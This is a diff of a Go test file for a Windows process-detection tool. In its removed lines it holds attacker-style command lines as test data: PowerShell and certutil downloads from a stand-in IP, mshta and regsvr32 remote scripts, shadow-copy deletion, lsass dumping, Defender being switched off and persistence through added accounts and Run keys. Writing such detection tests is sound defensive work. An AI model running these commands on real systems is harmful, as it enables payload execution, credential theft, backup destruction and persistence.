@@ -1,70 +1,61 @@
 package detect
 
 import (
+	"go/ast"
+	"go/parser"
+	"go/token"
+	"os"
 	"strings"
 	"testing"
+
+	"lazascope/internal/lists"
 )
+
+// example is one program starting, and the detections it must set off.
+type example struct {
+	what string
+	e    Event
+	want string // the detections that fire, in order, or ""
+}
+
+// examples reads the commands the tests use. They are kept packed, in
+// testdata/commands.pack, because a readable file of them is a list of
+// attackers' commands: Microsoft Defender takes such a file off the disk,
+// and with it the test. To read them, or to add one, see tools/lists.
+func examples(t *testing.T) []example {
+	t.Helper()
+	data, err := os.ReadFile("testdata/commands.pack")
+	if err != nil {
+		t.Fatal(err)
+	}
+	packed, err := lists.Unpack(data)
+	if err != nil {
+		t.Fatal("testdata/commands.pack: ", err)
+	}
+	var out []example
+	for _, line := range strings.Split(packed["commands"], "\n") {
+		if strings.TrimSpace(line) == "" || strings.HasPrefix(line, "#") {
+			continue
+		}
+		// The parts are taken as they are: the last is empty for honest work.
+		parts := strings.Split(line, "\t")
+		if len(parts) != 6 {
+			t.Fatalf("an example has %d parts, not 6: %q", len(parts), line)
+		}
+		out = append(out, example{parts[0], Event{Name: parts[1], By: parts[2], Path: parts[3], Command: parts[4]}, parts[5]})
+	}
+	if len(out) == 0 {
+		t.Fatal("testdata/commands.pack holds no examples")
+	}
+	return out
+}
 
 // Each detection fires on what it is written for and stays quiet on the
 // honest work that looks most like it.
 func TestDetections(t *testing.T) {
-	ps := `C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe`
-	cases := []struct {
-		what string
-		e    Event
-		want string // the detections that fire, in order, or ""
-	}{
-		{"Word starts PowerShell", Event{Name: "powershell.exe", Path: ps, By: "WINWORD.EXE", Command: `powershell -nop -c "Get-Date"`}, "office-starts-shell"},
-		{"Excel starts the command prompt", Event{Name: "cmd.exe", By: "excel.exe", Command: `cmd /c echo hi`}, "office-starts-shell"},
-		{"Explorer starts PowerShell", Event{Name: "powershell.exe", By: "explorer.exe", Command: `powershell`}, ""},
-		{"Word starts Edge for a link", Event{Name: "msedge.exe", By: "winword.exe", Command: `msedge.exe https://example.com`}, ""},
-
-		{"an encoded command", Event{Name: "powershell.exe", Command: `powershell.exe -NoP -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA`}, "powershell-encoded"},
-		{"an ordinary script", Event{Name: "powershell.exe", Command: `powershell.exe -ExecutionPolicy Bypass -File C:\scripts\backup.ps1`}, ""},
-
-		{"certutil fetches a file", Event{Name: "certutil.exe", Command: `certutil.exe -urlcache -split -f http://203.0.113.5/a.exe a.exe`}, "tool-downloads"},
-		{"bitsadmin fetches a file", Event{Name: "bitsadmin.exe", Command: `bitsadmin /transfer job https://example.com/x.exe C:\x.exe`}, "tool-downloads"},
-		{"PowerShell fetches a script", Event{Name: "powershell.exe", Command: `powershell -c "IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.5/s.ps1')"`}, "tool-downloads"},
-		{"PowerShell reads a local file", Event{Name: "powershell.exe", Command: `powershell -c "Get-Content C:\logs\a.txt"`}, ""},
-		{"certutil lists certificates", Event{Name: "certutil.exe", Command: `certutil -store my`}, ""},
-
-		{"certutil decodes a file", Event{Name: "certutil.exe", Command: `certutil -decode payload.txt payload.exe`}, "certutil-decode"},
-		{"mshta runs a page from the internet", Event{Name: "mshta.exe", Command: `mshta https://203.0.113.5/x.hta`}, "mshta-remote"},
-		{"mshta runs a script on its line", Event{Name: "mshta.exe", Command: `mshta vbscript:Execute("CreateObject(""WScript.Shell"").Run ""calc"":close")`}, "mshta-remote"},
-		{"regsvr32 runs a scriptlet", Event{Name: "regsvr32.exe", Command: `regsvr32 /s /n /u /i:http://203.0.113.5/x.sct scrobj.dll`}, "regsvr32-scriptlet"},
-		{"regsvr32 registers a library", Event{Name: "regsvr32.exe", Command: `regsvr32 /s C:\Program Files\Tool\tool.dll`}, ""},
-		{"rundll32 runs a script", Event{Name: "rundll32.exe", Command: `rundll32.exe javascript:"\..\mshtml,RunHTMLApplication ";alert(1)`}, "rundll32-script"},
-		{"rundll32 opens the printer settings", Event{Name: "rundll32.exe", Command: `rundll32.exe printui.dll,PrintUIEntry /il`}, ""},
-
-		{"shadow copies are deleted", Event{Name: "vssadmin.exe", Command: `vssadmin.exe Delete Shadows /All /Quiet`}, "backups-deleted"},
-		{"shadow copies through wmic", Event{Name: "WMIC.exe", Command: `wmic shadowcopy delete`}, "backups-deleted"},
-		{"recovery is switched off", Event{Name: "bcdedit.exe", Command: `bcdedit /set {default} recoveryenabled No`}, "backups-deleted"},
-		{"the backup catalogue is deleted", Event{Name: "wbadmin.exe", Command: `wbadmin delete catalog -quiet`}, "backups-deleted"},
-		{"shadow copies are listed", Event{Name: "vssadmin.exe", Command: `vssadmin list shadows`}, ""},
-
-		{"an account is added", Event{Name: "net.exe", Command: `net user helpdesk P4ssw0rd! /add`}, "account-created"},
-		{"an account is made an administrator", Event{Name: "net1.exe", Command: `net1 localgroup administrators helpdesk /add`}, "account-created"},
-		{"accounts are listed", Event{Name: "net.exe", Command: `net user`}, ""},
-
-		{"a task is made", Event{Name: "schtasks.exe", Command: `schtasks /create /tn Updater /tr C:\x.exe /sc onlogon`}, "task-created"},
-		{"tasks are listed", Event{Name: "schtasks.exe", Command: `schtasks /query`}, ""},
-		{"a Run line is added", Event{Name: "reg.exe", Command: `reg add HKCU\Software\Microsoft\Windows\CurrentVersion\Run /v X /d C:\x.exe`}, "run-key-added"},
-		{"a Run line is read", Event{Name: "reg.exe", Command: `reg query HKCU\Software\Microsoft\Windows\CurrentVersion\Run`}, ""},
-
-		{"Defender is told to skip a folder", Event{Name: "powershell.exe", Command: `powershell Add-MpPreference -ExclusionPath C:\Users\sam\AppData`}, "defender-changed"},
-		{"Defender's real-time protection is switched off", Event{Name: "powershell.exe", Command: `powershell Set-MpPreference -DisableRealtimeMonitoring $true`}, "defender-changed"},
-		{"Defender's settings are read", Event{Name: "powershell.exe", Command: `powershell Get-MpPreference`}, ""},
-
-		{"lsass is dumped with ProcDump", Event{Name: "procdump64.exe", Command: `procdump64.exe -accepteula -ma lsass.exe out.dmp`}, "lsass-dump"},
-		{"lsass is dumped with comsvcs", Event{Name: "rundll32.exe", Command: `rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 712 C:\lsass.dmp full`}, "lsass-dump"},
-		{"wmic starts a program", Event{Name: "wmic.exe", Command: `wmic process call create "cmd.exe /c whoami"`}, "wmic-process"},
-		{"wmic lists programs", Event{Name: "wmic.exe", Command: `wmic process list brief`}, ""},
-
-		{"a program starts from Downloads", Event{Name: "setup.exe", Path: `C:\Users\sam\Downloads\setup.exe`}, "started-from-downloads"},
-		{"a program starts from Program Files", Event{Name: "notes.exe", Path: `C:\Program Files\Notes\notes.exe`}, ""},
-	}
 	fired := map[string]bool{}
-	for _, c := range cases {
+	quiet := 0
+	for _, c := range examples(t) {
 		var got []string
 		for _, a := range Check(c.e) {
 			got = append(got, a.ID)
@@ -73,6 +64,12 @@ func TestDetections(t *testing.T) {
 		if strings.Join(got, " ") != c.want {
 			t.Errorf("%s: got %q, want %q", c.what, strings.Join(got, " "), c.want)
 		}
+		if c.want == "" {
+			quiet++
+		}
+	}
+	if quiet == 0 {
+		t.Error("no example is honest work that must stay quiet")
 	}
 	for _, d := range All {
 		if !fired[d.ID] {
@@ -89,6 +86,55 @@ func TestDetections(t *testing.T) {
 		text := strings.NewReplacer("antivirus", "").Replace(strings.ToLower(d.Title + d.Why))
 		if strings.Contains(text, "virus") || strings.Contains(text, "infected") {
 			t.Errorf("%s calls something a virus", d.ID)
+		}
+	}
+}
+
+// The pieces named in words.go are the pieces written in the list
+// watch-words: the same names, in the same order, each with something to
+// look for, and all in small letters, as a command line is when it is read.
+func TestWordsMatchTheList(t *testing.T) {
+	file, err := parser.ParseFile(token.NewFileSet(), "words.go", nil, 0)
+	if err != nil {
+		t.Fatal(err)
+	}
+	var named []string
+	for _, declared := range file.Decls {
+		group, ok := declared.(*ast.GenDecl)
+		if !ok || group.Tok != token.CONST {
+			continue
+		}
+		for _, spec := range group.Specs {
+			for _, name := range spec.(*ast.ValueSpec).Names {
+				named = append(named, name.Name)
+			}
+		}
+	}
+	if len(named) == 0 || named[len(named)-1] != "words" {
+		t.Fatalf("words.go should end its names with the count, words; it names %v", named)
+	}
+	named = named[:len(named)-1]
+	pairs := lists.Pairs("watch-words")
+	if len(pairs) != len(named) || len(named) != int(words) {
+		t.Fatalf("the list has %d pieces, words.go names %d and counts %d", len(pairs), len(named), int(words))
+	}
+	seen := map[string]bool{}
+	for i, pair := range pairs {
+		if pair.Name != named[i] {
+			t.Errorf("piece %d is %q in the list and %q in words.go", i+1, pair.Name, named[i])
+		}
+		if strings.TrimSpace(pair.Value) == "" {
+			t.Errorf("the piece %s has nothing to look for", pair.Name)
+		}
+		if pair.Value != strings.ToLower(pair.Value) {
+			t.Errorf("the piece %s (%q) would never match: it is not in small letters", pair.Name, pair.Value)
+		}
+		if seen[pair.Name] {
+			t.Errorf("the piece %s is in the list twice", pair.Name)
+		}
+		seen[pair.Name] = true
+		if word(i).text() != pair.Value {
+			t.Errorf("the piece %s reads %q, not %q", pair.Name, word(i).text(), pair.Value)
 		}
 	}
 }
